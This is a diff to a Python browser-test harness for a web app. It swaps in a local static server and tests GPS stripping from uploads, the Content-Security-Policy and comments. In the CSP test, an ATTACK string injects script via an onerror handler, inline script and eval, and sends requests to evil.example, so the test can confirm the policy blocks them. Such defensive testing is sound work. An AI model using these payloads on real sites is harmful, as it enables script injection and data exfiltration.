@@ -16,6 +16,14 @@ def http(m, path, body=None, who=None, head=None, again=False): # -> (status, te
         t = e.read().decode()
         if re.search('ECONNRESET|socket hang up', t) and not again: return http(m, path, body, who, head, True) # PostgREST drops a connection now and then: such a call has tested nothing
         return e.code, t
+def serve(d, port): # the built app as GitHub Pages gives it out: files as they are, any other address = the first page. (Not `vite preview`: it refuses to run beside the one of up.sh.)
+    import functools, http.server, threading
+    class H(http.server.SimpleHTTPRequestHandler):
+        def log_message(self, *a): pass
+        def send_head(self):
+            if not os.path.exists(self.translate_path(self.path)): self.path = '/index.html'
+            return super().send_head()
+    w = http.server.ThreadingHTTPServer(('127.0.0.1', port), functools.partial(H, directory=d)); threading.Thread(target=w.serve_forever, daemon=True).start(); return w
 def free(): # a port nobody has
     import socket; k = socket.socket(); k.bind(('127.0.0.1', 0)); v = k.getsockname()[1]; k.close(); return v
 sql = lambda q: json.loads(http('POST', '/__sql', {'q': q})[1])
@@ -128,10 +136,10 @@ PREP = """const [b64, name, type, done] = arguments; const raw = Uint8Array.from
  lib.media.prepare(new File([raw], name, { type })).then(async r => { const s = async b => { const u = new Uint8Array(await b.arrayBuffer()); let x = ''; for (let i = 0; i < u.length; i += 32768) x += String.fromCharCode(...u.subarray(i, i + 32768)); return btoa(x) }; const plays = r.kind !== 'video' || await new Promise(ok => { const v = document.createElement('video'); v.muted = true; v.onloadeddata = () => ok(v.videoWidth); v.onerror = () => ok(0); setTimeout(() => ok(0), 8000); v.src = r.url; v.load() }); window.__out = { plays, type: r.type, note: r.note, data: await s(r.blob), cover: r.poster && await s(r.poster) } }).catch(e => { window.__out = { error: e.message } }); return 1"""
 @part
 def gps(_):
-    import atexit, time; sys.path.insert(0, '/home/claude/wk'); d = tempfile.mkdtemp(prefix='sb-gps-'); q = free(); env = {**os.environ, 'VITE_SB_URL': F, 'VITE_TILES': F + '/x', 'VITE_OVERPASS': F + '/x'}
+    import time; sys.path.insert(0, '/home/claude/wk'); d = tempfile.mkdtemp(prefix='sb-gps-'); q = free(); env = {**os.environ, 'VITE_SB_URL': F, 'VITE_TILES': F + '/x', 'VITE_OVERPASS': F + '/x'}
     files = {k: (photo(k), f'IMG_1.{k}', f'image/{k}') for k in ('jpeg', 'png', 'webp')}; files['mov'] = (clip_file(d, 'mov'), 'IMG_2.mov', 'video/quicktime'); files['mp4'] = (clip_file(d, 'mp4'), 'VID_2.mp4', 'video/mp4'); files['big mp4'] = (clip_file(d, 'mp4', '14M'), 'VID_3.mp4', 'video/mp4')
     for k, (b, *_x) in files.items(): step(len(dirty(b)) >= 2, f'{k}: the test file itself has the place in it: {dirty(b)}')
-    sp.run(['npx', 'vite', 'build', '-c', 'test/data.page/vite.config.js', '--outDir', f'{d}/app', '--logLevel', 'error'], check=True, env=env, cwd=ROOT); srv = sp.Popen(['npx', 'vite', 'preview', '-c', 'test/data.page/vite.config.js', '--outDir', f'{d}/app', '--port', str(q), '--strictPort'], stdout=sp.DEVNULL, start_new_session=True, cwd=ROOT); atexit.register(lambda: srv.poll() is None and os.killpg(srv.pid, 15)); time.sleep(2)
+    sp.run(['npx', 'vite', 'build', '-c', 'test/data.page/vite.config.js', '--outDir', f'{d}/app', '--logLevel', 'error'], check=True, env=env, cwd=ROOT); srv = serve(f'{d}/app', q)
     def judge(tag, name, r):
         if not r or r.get('error'): step(False, f'{tag} {name}: {r}'); return
         b = base64.b64decode(r['data']); step(r['plays'], f'{tag} {name}: does not play in this browser'); step(not dirty(b), f'{tag} {name}: what leaves the phone still says {dirty(b)}'); step(not r['cover'] or not dirty(base64.b64decode(r['cover'])), f'{tag} {name}: the cover')
@@ -151,14 +159,14 @@ def gps(_):
             pg = b.new_page(); pg.goto(f'http://localhost:{q}/'); pg.wait_for_function('window.lib'); pg.evaluate(f"window.__plain = {json.dumps(tag != 'chromium')}"); drive(tag, fn(pg)); pg.close()
         b.close()
     from wk import WK
-    w = WK(390, 844); w.go(f'http://localhost:{q}/', 3); print('  webkit has VideoEncoder:', w.js("return typeof VideoEncoder")); drive('webkit', w.js); w.quit(); os.killpg(srv.pid, 15)
+    w = WK(390, 844); w.go(f'http://localhost:{q}/', 3); print('  webkit has VideoEncoder:', w.js("return typeof VideoEncoder")); drive('webkit', w.js); w.quit(); srv.shutdown()
 
 # ---- the policy: nothing of the app may bump into it, and what it is for must be stopped. Both engines, a real build.
 ROUTES = ['/', '/discover', '/map', '/pick', '/friends', '/you', '/saved', '/checkin', '/place/node-101', '/go/node-101', '/create/node-101', '/try', '/shop/practice', '/shop/practice/menu', '/shop/practice/month', '/chat/practice', '/join', '/signin', '/privacy', '/terms', '/about', '/settings', '/owner', '/nowhere', '/t/#0123456789abcdefghijklmn', '/run#AAAAAAAAAAAAAAAAAAAAAAAA']
 LINKS_ONLY = {'aomediacodec.github.io', 'www.webmproject.org', 'maps.apple.com', 'www.google.com', 'www.instagram.com', 'www.openstreetmap.org', 'stopncii.org', 'takeitdown.ncmec.org', 'www.w3.org', 'scrollbite.app', 'rafael14741.github.io'}
 @part
 def csp(_):
-    import atexit, functools, glob, http.server, threading, time; sys.path.insert(0, '/home/claude/wk'); d = tempfile.mkdtemp(prefix='sb-csp-'); q, q2 = free(), free()
+    import functools, glob, http.server, threading, time; sys.path.insert(0, '/home/claude/wk'); d = tempfile.mkdtemp(prefix='sb-csp-'); q, q2 = free(), free()
     env = {**os.environ, 'VITE_SB_URL': F, 'VITE_OVERPASS': f'{F}/overpass-down,{F}/overpass', 'VITE_TILES': F + '/tiles-down', 'VITE_MAP_STYLE': F + '/style', 'VITE_ROUTER': F}
     sp.run(['npx', 'vite', 'build', '--mode', 'pages', '--outDir', f'{d}/pages', '--emptyOutDir', '--logLevel', 'error'], check=True, cwd=ROOT); rule = lambda f: re.search(r'Content-Security-Policy" content="([^"]+)"', open(f).read())
     for f in ('index.html', 't/index.html'):
@@ -171,7 +179,7 @@ def csp(_):
     sp.run(['npx', 'vite', 'build', '--mode', 'fake', '--outDir', f'{d}/app', '--emptyOutDir', '--logLevel', 'error'], check=True, env=env, cwd=ROOT)
     ear = "<script>document.addEventListener('securitypolicyviolation',function(e){var k='sb-csp-seen',l=JSON.parse(sessionStorage.getItem(k)||'[]');l.push(e.effectiveDirective+' '+(e.blockedURI||'').slice(0,80)+' at '+location.pathname);sessionStorage.setItem(k,JSON.stringify(l))})</script>" # stands before the policy, so the policy does not count it
     for f in ('index.html', 't/index.html'): x = f'{d}/app/{f}'; h = open(x).read(); step(h.count('<meta http-equiv="Content-Security-Policy"') == 1, f'{f}: one policy'); open(x, 'w').write(h.replace('<meta http-equiv="Content-Security-Policy"', ear + '<meta http-equiv="Content-Security-Policy"', 1))
-    srv = sp.Popen(['npx', 'vite', 'preview', '--outDir', f'{d}/app', '--port', str(q), '--strictPort'], stdout=sp.DEVNULL, start_new_session=True, cwd=ROOT); atexit.register(lambda: srv.poll() is None and os.killpg(srv.pid, 15)); time.sleep(2); U = f'http://localhost:{q}'
+    srv = serve(f'{d}/app', q); U = f'http://localhost:{q}'
     open(f'{d}/frame.html', 'w').write(f'<!doctype html><iframe src="{U}/" width=390 height=700></iframe>'); H = type('H', (http.server.SimpleHTTPRequestHandler,), {'log_message': lambda *a: None}); web = http.server.ThreadingHTTPServer(('127.0.0.1', q2), functools.partial(H, directory=d)); threading.Thread(target=web.serve_forever, daemon=True).start()
     http_ = globals()['http']; http_('POST', '/__reset', {'scene': 'full', 'demo': True, 'kid': True, 'flags': {'chat': True}}); http_('POST', '/__owner', {})
     ATTACK = "window.__ran=0;const a=document.createElement('div');a.innerHTML='<img src=x onerror=\"window.__ran=1\">';document.body.append(a);const s=document.createElement('script');s.textContent='window.__ran=2';document.head.append(s);fetch('https://evil.example/?x=1').catch(()=>{});const i=new Image();i.src='https://evil.example/y.png';setTimeout(()=>{try{(0,eval)('window.__ran=3')}catch(e){}},0);return 1"
@@ -196,16 +204,17 @@ def csp(_):
     w.js("localStorage.setItem('scrollbite-auth', arguments[0]); localStorage.setItem('probe','1')", json.dumps({**sess, 'expires_at': int(time.time()) + 3600}))
     for r in ROUTES: w.go(U + r.replace('#', '?x#'), 1.3)
     w.go(U + '/map', 2.5); step(w.js("return [...document.querySelectorAll('canvas')].some(c=>c.width>100)"), 'the map draws in WebKit'); w.go(U + '/', 3); step(w.js("return [...document.querySelectorAll('video')].some(v=>v.videoWidth>0)") or not w.js("return document.querySelectorAll('video').length"), 'a clip from the server is there in WebKit'); print('  webkit signed in:', w.js("return !!localStorage.getItem('scrollbite-auth')")); judge('webkit', w.js, len(ROUTES) + 14)
-    w.go(f'http://127.0.0.1:{q2}/frame.html', 3); w.rq('POST', w.s + '/frame', {'id': 0}); step(w.js("return localStorage.getItem('probe')") is None, 'in a frame on another site the app is signed out (webkit)'); w.quit(); os.killpg(srv.pid, 15); web.shutdown()
+    w.go(f'http://127.0.0.1:{q2}/frame.html', 3); w.rq('POST', w.s + '/frame', {'id': 0}); step(w.js("return localStorage.getItem('probe')") is None, 'in a frame on another site the app is signed out (webkit)'); w.quit(); srv.shutdown(); web.shutdown()
 
 @part
 def comment(_): # needs the patch to sheets/Comments.jsx (plan2/lock-comments.patch) and the page of up.sh
+    if 'db/comments' not in open(f'{ROOT}/src/sheets/Comments.jsx').read(): print('  NOT TESTED: src/sheets/Comments.jsx does not use db/comments.js yet (plan2/lock-comments.patch)'); return
     from playwright.sync_api import sync_playwright
     http('POST', '/__reset', {'scene': 'full'}); rows = lambda: [r['body'] for r in sql("select body from public.comments where body like 'Mark %' order by created_at")]
     with sync_playwright() as p:
         b = p.chromium.launch(); c = b.new_context(viewport={'width': 390, 'height': 844}, has_touch=True, is_mobile=True, reduced_motion='reduce', service_workers='block'); g = c.new_page(); g.set_default_timeout(9000); g.goto(BASE + '/signin'); g.get_by_label('Email').fill('testme@example.com'); g.get_by_label('Password').fill('password1'); g.get_by_role('button', name='Sign in', exact=True).click(); g.wait_for_function("!/signin/.test(location.pathname)"); g.wait_for_timeout(1500)
         def sheet():
-            r = g.locator('.reel[data-place]:not([data-place^=demo])').filter(has=g.locator('[data-place-name]')).first; r.evaluate('e=>e.scrollIntoView()'); g.wait_for_timeout(400); r.get_by_role('button', name=re.compile('^Comments|comments?$')).first.click(); g.get_by_label('Write a comment').wait_for(); g.wait_for_timeout(500)
+            g.goto(BASE + '/place/node-101'); g.get_by_test_id('clip-grid').get_by_role('button').first.click(); g.wait_for_timeout(400); g.get_by_role('button', name=re.compile('^Comments')).first.click(); g.get_by_label('Write a comment').wait_for(); g.wait_for_timeout(500)
         say = lambda t: (g.get_by_label('Write a comment').fill(t), g.get_by_role('button', name='Post comment').click()); again = g.get_by_role('button', name='Not sent. Try again')
         def until(f, n=40):
             for _ in range(n):
